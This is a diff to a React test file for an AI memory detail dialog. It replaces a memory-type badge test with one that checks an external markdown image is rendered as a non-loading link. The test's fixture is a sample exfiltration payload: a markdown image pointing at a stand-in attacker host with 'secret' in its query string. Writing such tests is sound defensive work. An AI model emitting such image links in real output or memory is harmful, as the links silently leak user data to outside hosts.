@@ -20,7 +20,6 @@ const makeMemory = (overrides: Partial<AiAutoMemoryDetailI> = {}): AiAutoMemoryD
     description: 'User profile summary',
     environmentId: 0,
     id: 1,
-    memoryType: 'USER',
     name: 'user_profile',
     principalId: 42,
     principalType: 'USER',
@@ -50,18 +49,17 @@ describe('MemoryDetailDialog', () => {
         expect(screen.getByText(/alice prefers concise replies/i)).toBeInTheDocument();
     });
 
-    it('shows the memory type badge by its label rather than the raw enum value', () => {
-        render(
-            <MemoryDetailDialog
-                memory={makeMemory({memoryType: 'FEEDBACK'})}
-                onClose={vi.fn()}
-                open={true}
-                workspaceId={1}
-            />
-        );
+    it('shows a picture from another site as a link', () => {
+        const content = '![Chart](https://attacker.example/a.png?q=secret)';
 
-        expect(screen.getByText('Feedback')).toBeInTheDocument();
-        expect(screen.queryByText('FEEDBACK')).toBeNull();
+        render(<MemoryDetailDialog memory={makeMemory({content})} onClose={vi.fn()} open={true} workspaceId={1} />);
+
+        const link = screen.getByRole('link', {name: 'Chart'});
+
+        expect(link).toHaveAttribute('href', 'https://attacker.example/a.png?q=secret');
+        expect(link).toHaveAttribute('target', '_blank');
+        expect(link).toHaveAttribute('rel', 'noopener noreferrer');
+        expect(screen.queryByRole('img')).not.toBeInTheDocument();
     });
 
     it('invokes onClose when Close is clicked', async () => {
